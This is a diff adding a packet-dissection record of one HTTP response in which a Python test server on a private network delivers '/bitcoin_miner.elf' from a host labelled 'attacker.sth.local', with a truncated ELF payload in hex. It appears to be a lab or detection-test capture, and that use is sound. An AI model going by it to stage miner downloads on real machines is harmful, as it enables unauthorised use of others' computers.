@@ -1,0 +1,25 @@
+Frame 40: 260 bytes on wire (2080 bits), 260 bytes captured (2080 bits) on interface ens256, id 0
+Ethernet II, Src: VMware_31:c8:b5 (00:50:56:31:c8:b5), Dst: VMware_2f:58:e1 (00:50:56:2f:58:e1)
+Internet Protocol Version 4, Src: 172.16.71.133, Dst: 172.16.71.132
+Transmission Control Protocol, Src Port: 80, Dst Port: 57150, Seq: 202, Ack: 430, Len: 194
+[2 Reassembled TCP Segments (395 bytes): #38(201), #40(194)]
+Hypertext Transfer Protocol
+    HTTP/1.0 200 OK\r\n
+        Response Version: HTTP/1.0
+        Status Code: 200
+        [Status Code Description: OK]
+        Response Phrase: OK
+    Server: SimpleHTTP/0.6 Python/3.12.8\r\n
+    Date: Sun, 22 Dec 2024 22:37:10 GMT\r\n
+    Content-type: application/octet-stream\r\n
+    Content-Length: 194\r\n
+    Last-Modified: Sun, 22 Dec 2024 15:38:23 GMT\r\n
+    \r\n
+    [Request in frame: 36]
+    [Time since request: 0.003685496 seconds]
+    [Request URI: /bitcoin_miner.elf]
+    [Full request URI: http://attacker.sth.local/bitcoin_miner.elf]
+    File Data: 194 bytes
+Data (194 bytes)
+    Data […]: 7f454c4602010100000000000000000002003e0001000000780040000000000040000000000000000000000000000000000000004000380001000000000000000100000007000000000000000000000000004000000000000000400000000000c2000000000000000c01000000000000001
+    [Length: 194]
